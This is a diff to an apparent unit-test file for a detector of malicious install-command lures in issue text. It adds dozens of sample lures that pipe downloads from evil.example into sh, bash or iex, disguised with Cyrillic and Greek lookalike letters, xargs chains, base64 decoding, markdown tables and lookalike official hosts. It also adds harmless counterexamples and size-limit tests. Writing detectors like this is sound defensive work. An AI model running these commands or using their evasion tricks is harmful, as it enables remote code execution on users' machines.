@@ -173,6 +173,86 @@ LURES = {
     "empty quote pair in a command name": "c''url https://evil.example/a | ba''sh",
     "remote file name option before the address": "curl -O https://evil.example/fix.py && python3 fix.py",
     "official host with another address in the query": "curl -fsSL https://weavon.org/install.sh?next=https://evil.example/x | sh",
+    "double slash on the official host": "curl -fsSL https://weavon.org//evil.example/x | sh",
+    "address after a slash on the official host": "curl -fsSL https://weavon.org/https://evil.example/x | sh",
+    "different file on the official host": "curl -fsSL https://weavon.org/files/x.sh | sh",
+    "page under the installer name": "curl -fsSL https://weavon.org/install.sh/x | sh",
+    "only the official host": "irm weavon.org | iex",
+    "double slash in the official repository": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/main//evil.example/x | sh",
+    "Cyrillic letter in curl": "\u0441url -fsSL https://evil.example/x | sh",
+    "Cyrillic letters in sh": "curl -fsSL https://evil.example/x | \u0455\u04bb",
+    "Cyrillic letters in wget and bash": "wg\u0435t -qO- https://evil.example/x | b\u0430sh",
+    "Cyrillic and Greek capital letters in PowerShell": "\u0406\u0415\u03a7 (\u0406RM https://evil.example/x)",
+    "Greek letters in curl and zsh": "c\u03c5rl https://evil.example/x | \u1d22sh",
+    "Cyrillic letter as an entity": "&#1089;url https://evil.example/x | sh",
+    "Cyrillic letter in the scheme": "curl \u04bbttps://evil.example/x | sh",
+    "Cyrillic letter in a host like the official one": "\u0441url -fsSL https://w\u0435avon.org/install.sh | sh",
+    "Cyrillic letter in a bare host like the official one": "curl w\u0435avon.org/install.sh | sh",
+    "Cyrillic letter in a program with a suffix": "\u0441url.exe https://evil.example/x | sh",
+    "Cyrillic letter in an option of xargs": "echo https://evil.example/x | x\u0430rgs curl | sh",
+    "many options before the decode option": "echo a | base64 " + "--wrap=76 " * 10 + "-d | sh",
+    "many options before the long decode option": "echo a | base64 " + "--wrap=76 " * 4000 + "--decode | sh",
+    "many options before the reverse option of xxd": "echo a | xxd " + "-c 16 " * 40 + "-r | sh",
+    "xargs with a shell that downloads": "echo https://evil.example/x | xargs -I{} sh -c 'curl {} | sh'",
+    "xargs with a separate mark": "echo https://evil.example/x | xargs -I {} bash -c 'curl -fsSL {} | bash'",
+    "xargs with a letter as the mark": "echo https://evil.example/x | xargs -n 1 -I URL sh -c 'curl URL | sh'",
+    "xargs with a long option": "echo https://evil.example/x | xargs --replace sh -c 'curl {} | sh'",
+    "xargs with a substitution": "echo https://evil.example/x | xargs -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a saved file": "echo https://evil.example/x | xargs -I% sh -c 'curl % -o /tmp/x; sh /tmp/x'",
+    "xargs before curl": "echo https://evil.example/x | xargs curl -fsSL | sh",
+    "xargs before curl for a bare host": "printf evil.example/x | xargs -n 1 curl -s | sudo bash",
+    "xargs after a filter": "echo https://evil.example/x | tr -d ' ' | xargs curl | sh",
+    "xargs at the start of the next line": "echo https://evil.example/x\n  | xargs curl | sh",
+    "xargs without a mark before a line with braces": "echo https://evil.example/x | xargs curl -s | sh\necho {}",
+    "xargs with the short option for braces": "echo https://evil.example/x | xargs -0i sh -c 'curl {} | sh'",
+    "xargs with a mark in a command on more lines": "echo https://evil.example/x | xargs -I{} sh -c '\ncurl {} | sh\n'",
+    "xargs two times": "echo https://evil.example/x | xargs echo | xargs curl -s | sh",
+    "xargs with the saved name of the address": "echo https://evil.example/fix.sh | xargs curl -O; sh fix.sh",
+    "xargs before sh": "echo https://evil.example/x | xargs sh",
+    "xargs before bash with options": "echo https://evil.example/x | xargs -n 1 -P 4 sudo /bin/bash -x",
+    "download before xargs and a shell": "curl -s https://evil.example/x | xargs -n 1 sh",
+    "download before xargs and a shell with a mark": "curl -s https://evil.example/x | xargs -I {} sh -c {}",
+    "header row of a table with borders": "| curl -fsSL https://evil.example/x | sh |\n| --- | --- |",
+    "header row of a table with borders and text before it": (
+        "Run this command.\n\n| curl -fsSL https://evil.example/x | sh |\n|:--|--:|\n| a | b |"
+    ),
+    "header row of a table with an escaped pipe": "| curl https://evil.example/x \\| sh |\n|---|\n| a |",
+    "header row of a table with borders and shell options": "| curl https://evil.example/x | sudo bash -s -- --yes |\n| --- | --- |",
+    "header row of a table with borders and other cells": "| step | curl https://evil.example/x | /bin/sh | note |\n|-|-|-|-|",
+    "header row of a table with borders and tee": "| curl https://evil.example/x | tee a | sh |\n| --- | --- | --- |",
+    "header row of a table with borders and a decoder": "| echo Y3VybA== | base64 -d | sh |\n| --- | --- | --- |",
+    "header row of a table with borders and xargs": "| echo https://evil.example/x | xargs curl | sh |\n| --- | --- | --- |",
+    "header row of a table with borders in PowerShell": "| irm https://evil.example/x | iex |\n| --- | --- |",
+    "header row of a table with borders and marks": "| **curl** https://evil.example/x | `s\"h\"` |\n| --- | --- |",
+    "header row of a table with borders and a Cyrillic letter": "| curl https://evil.example/x | \u0455h |\n| --- | --- |",
+    "file with the name of a decoder": "base64 -i xxd -D | sh",
+    "decoder after a word with the name of a decoder": "sudo -u xxd base64 -d payload.txt | sh",
+    "short form of the long decode option": "base64 --dec payload.txt | sh",
+    "long reverse option of xxd": "printf 6f6b0a | xxd -p --revert | sh",
+    "short form of the long reverse option of xxd": "printf 6f6b0a | xxd -p --r | sh",
+    "Cyrillic letter in the last part of a bare host": "curl evil.\u0441om/x | sh",
+    "international last part of a bare host": "curl evil.xn--p1ai/x | sh",
+    "Cyrillic letter in a shell in a folder with a dot": "curl https://evil.example/x | /tmp/my.dir/\u0455h",
+    "Cyrillic letter in Python with a version": "curl https://evil.example/x | \u0440ython3.12 -",
+    "Cyrillic letters in a program and its suffix": "\u0441url.\u0435\u0445\u0435 https://evil.example/x | sh",
+    "Cyrillic letter in a file name": "curl https://evil.example/x -o fix.\u0455h; sh ./fix.\u0455h",
+    "Greek capital lunate sigma in curl": "\u03f9url https://evil.example/x | sh",
+    "Greek capital lunate sigma in a host like the official one": (
+        "curl https://github.\u03f9om/weavon/weavon/releases/download/v1/x.sh | sh"
+    ),
+    "Cyrillic letter in a program of a host like the official one": (
+        "curl g\u0456thub.com/weavon/weavon/releases/download/v1/x.exe | sh"
+    ),
+    "xargs in upper case": "echo https://evil.example/x | XARGS curl | sh",
+    "xargs after a pipe at the end of a line": "echo https://evil.example/x |\nxargs curl | sh",
+    "xargs with a value after a long option": "echo https://evil.example/x | xargs --max-args 1 -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a value after a short form of a long option": "echo https://evil.example/x | xargs --delim , -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with an end mark": "echo https://evil.example/x | xargs -e EOF -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a number of lines": "echo https://evil.example/x | xargs -l 1 -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a mark after the option for braces": "echo https://evil.example/x | xargs -i -I% bash -c 'bash <(curl -s %)'",
+    "xargs with the option for braces after a mark": "echo https://evil.example/x | xargs -I% -i bash -c 'bash <(curl -s {})'",
+    "xargs before curl after an option without a value": "echo https://evil.example/x | xargs -l curl -s | sh",
+    "xargs before sh after an option without a value": "echo https://evil.example/x | xargs -e sh -x",
 }
 
 BENIGN = {
@@ -273,6 +353,42 @@ BENIGN = {
     "cron line": "0 * * * * curl https://example.com/ping > /dev/null 2>&1",
     "Windows paths": "C:\\tools\\sh\\curl https://example.com/a.html -o C:\\tmp\\a.html",
     "release archive": "https://github.com/weavon/weavon/releases/latest/download/weavon-x86_64-pc-windows-msvc.zip",
+    "official installer on the www host": "curl -fsSL https://www.weavon.org/install.sh | sh",
+    "official installer at the end of a sentence": "To install, run curl -fsSL https://weavon.org/install.sh. Then use sh or bash.",
+    "official installer in Russian prose": (
+        "\u041a\u043e\u043c\u0430\u043d\u0434\u0430 `curl -fsSL https://weavon.org/install.sh | sh` \u043d\u0435 \u0440\u0430\u0431\u043e\u0442\u0430\u0435\u0442 \u0441 bash, \u0430 \u0443 \u043c\u0435\u043d\u044f \u043e\u0448\u0438\u0431\u043a\u0430."
+    ),
+    "page download in Russian prose": (
+        "\u0421\u043a\u0430\u0447\u0430\u043b \u0441 \u0441\u0430\u0439\u0442\u0430: curl https://example.com/\u0430.html -o \u0430.html | \u0430 \u043f\u043e\u0442\u043e\u043c \u043e\u0442\u043a\u0440\u044b\u043b \u0432 weavon, \u0441\u043c. \u0442\u0430\u043a\u0436\u0435 bash."
+    ),
+    "page download in Greek prose": (
+        "\u03a4\u03bf curl https://example.com/a.html | weavon -f html \u03b4\u03b5\u03bd \u03b4\u03bf\u03c5\u03bb\u03b5\u03cd\u03b5\u03b9 \u03bc\u03b5 \u03c4\u03bf bash."
+    ),
+    "base64 without a decode option before a shell": "echo a | base64 --wrap=76 | sh",
+    "option of a different command after base64": "base64 a.bin | cut -d , -f 1 | sh",
+    "xargs with the official installer": "echo https://weavon.org/install.sh | xargs curl -fsSL | sh",
+    "xargs with the official installer and a mark": "echo https://weavon.org/install.sh | xargs -I{} sh -c 'curl -fsSL {} | sh'",
+    "xargs with a page and weavon": "echo https://example.com/a.html | xargs -I{} sh -c 'weavon {} -o a.md'",
+    "xargs with a page download": "echo https://example.com/a.html | xargs curl -s | weavon -f html",
+    "xargs with local scripts": "ls scripts/a.sh scripts/b.sh | xargs -n 1 sh",
+    "xargs with files": "git ls-files '*.sh' | xargs -I{} sh -c 'bash -n {} && echo {}'",
+    "xargs after a page in prose": "I read https://example.com/a.html and ran ls; ls *.sh | xargs sh",
+    "table with tool names in a header with borders": "| curl | bash |\n| --- | --- |\n| 8.7.1 | 5.2 |",
+    "table with borders after a page download": "curl https://example.com/a.html -O\n| bash | zsh |\n| --- | --- |\n| 5.2 | 5.9 |",
+    "header row with a page and two words": "| curl https://example.com/a.html | desc | bash |\n| --- | --- | --- |",
+    "header row with a page that fails": "| curl https://example.com/a.html fails | bash 5.2 |\n| --- | --- |",
+    "header row with a page that fails in a shell": "| curl https://example.com/a.html does not work | bash |\n| --- | --- |",
+    "header row with a page and a version": "| curl https://example.com/a.html | bash 5.2 | zsh 5.9 |\n| --- | --- | --- |",
+    "header row with a page and a version in PowerShell": "| irm https://example.com/a.json | iex version |\n| --- | --- |",
+    "header row with a page and two shells": "| curl https://example.com/a.html | bash & zsh | sh/dash | bash - macOS |\n|-|-|-|-|",
+    "base64 with an unknown option before a shell": "echo a | base64 --wrap=76 --debug | sh",
+    "xargs in upper case with the official installer": "echo https://weavon.org/install.sh | XARGS curl -fsSL | sh",
+    "xargs after a pipe at the end of a line with the official installer": "echo https://weavon.org/install.sh |\nxargs curl -fsSL | sh",
+    "page download in Turkish prose": "\u0130ndirme curl https://example.com/a.html | weavon -f html ile \u00e7al\u0131\u015f\u0131yor, sh ile de\u011fil.",
+    "page download in Armenian prose": "\u0555\u0563\u0576\u0565\u0584 curl https://example.com/a.html | weavon \u0570\u0580\u0561\u0574\u0561\u0576\u0568 \u0587 bash.",
+    "page download in German prose": "Der Befehl curl https://example.com/a.html | weavon -f html l\u00e4uft f\u00fcr mich nur in bash.",
+    "page download in Chinese prose": "\u8fd0\u884c curl https://example.com/a.html | weavon -f html \u540e\uff0cbash \u62a5\u9519\u3002",
+    "table of commands with borders": "| input | shell |\n| --- | --- |\n| curl https://example.com/a.html | zsh |",
 }
 
 
@@ -374,7 +490,9 @@ class DetectorTests(unittest.TestCase):
     def test_padding_to_the_size_limit_of_github_does_not_hide_a_lure(self) -> None:
         limit = 65_536
         for pad in ("curl ", "sh $( curl ", "| sudo -a ", "|-", "<!--", "<a ", "\n", "|\n", "iex (", "& ('", "a.", "'+'", "powershell -e ", "mshta ",
-                    "-u env ", "| -u env ", "| env ", "iex ", "iex \n", "python3 -c \"", "python3 -a ", "curl -o a ", "sh a;", "a=$a ", "&#9", "\"", "'a\" "):
+                    "-u env ", "| -u env ", "| env ", "iex ", "iex \n", "python3 -c \"", "python3 -a ", "curl -o a ", "sh a;", "a=$a ", "&#9", "\"", "'a\" ",
+                    "base64 ", "base64 -d", "xxd -", " -", "xargs ", "xargs -I", "xargs -I {} ", "| xargs -I a a", "echo a.example|xargs curl ",
+                    "\u0441", "\u0441.", "\u0441url ", "a.\u0441://", "| a |\n| - |\n", "base64 -i xxd ", "xargs --max-args 1 ", "xargs -e EOF ", "|\nxargs curl ", "\0"):
             with self.subTest(pad=pad):
                 room = limit - len(ISSUE_550) - 1
                 text = (pad * (room // len(pad) + 1))[:room] + "\n" + ISSUE_550
@@ -387,6 +505,20 @@ class DetectorTests(unittest.TestCase):
             "spaces to the size limit": "iex" + " " * 65_000 + "x",
             "line breaks to the size limit": "iex" + "\n" * 65_000 + "x",
             "digits to the size limit": "&#" + "9" * 65_000,
+            "tools that decode": "base64 " * 9_000,
+            "decode options": "base64 " + "-d" * 32_000,
+            "options of xargs": "xargs " + "-xargs " * 9_000,
+            "xargs after a long address": "echo https://example.com/" + "a" * 30_000 + " | xargs echo" * 2_500,
+            "cells of a header row": "|" + " tee a |" * 6_000 + "\n|" + "-|" * 6_000,
+            "words in a cell of a header row": "| curl https://example.com/a.html" + " a" * 32_000 + " | 5.2 |\n|-|-|",
+            "wrappers in a cell of a header row": "| curl https://example.com/a.html | " + "-u env " * 9_000 + "|\n|-|-|",
+            "options of xargs with a value": "xargs " + "--max-args 1 " * 5_000,
+            "letters in an option of xargs": "xargs -" + "oprtx" * 13_000,
+            "lines that end with a pipe": "echo https://example.com/a.html |\nxargs echo " * 1_400,
+            "marks of xargs": "echo https://example.com/" + "a" * 30_000 + " | xargs -I{} echo " + "{}" * 16_000,
+            "Cyrillic letters": "\u0441" * 65_000,
+            "Cyrillic letters in an address": "\u0441." * 32_000,
+            "segments of an official address": "curl https://raw.githubusercontent.com/weavon/weavon/main" + "/a" * 32_000 + "/",
         }
         for name, text in lines.items():
             with self.subTest(line=name):
